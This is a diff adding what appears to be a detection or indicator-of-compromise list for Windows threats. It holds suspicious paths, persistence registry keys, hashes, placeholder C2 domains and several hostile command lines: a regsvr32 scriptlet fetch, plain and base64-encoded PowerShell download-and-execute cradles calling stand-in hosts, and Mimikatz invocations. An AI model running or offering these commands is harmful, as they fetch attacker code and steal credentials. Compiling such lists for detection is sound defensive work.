@@ -1,0 +1,22 @@
+C:\Windows\Temp\svchost.exe
+C:\Users\Public\svchost.exe
+rundll32.exe C:\Windows\Temp\malware.dll
+regsvr32.exe /s /u /i:http://evil.com/scr.txt scrobj.dll
+powershell.exe -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://malicious.domain/script.ps1')"
+powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB2AGkAbAAuAGMAbwBtAC8AcwBjAHIAaQBwAHQALgBwAHMAMQAnACkA
+Invoke-Mimikatz
+Invoke-ReflectivePEInjection
+malware-domain.com
+evil.c2server.net
+update.windows-defender-security[.]com
+"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36 EvilBot"
+\b(45\.33\.\d{1,3}\.\d{1,3})\b
+44d88612fea8a8f36de82e1278abb02f
+e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate
+HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\JavaUpdate
+%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\systemhelper.exe
+invoice.pdf.exe
+document.doc.js
+photo.jpg.vbs
+\x00\x00\x00\x00\xff\xff\xff\xff\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00
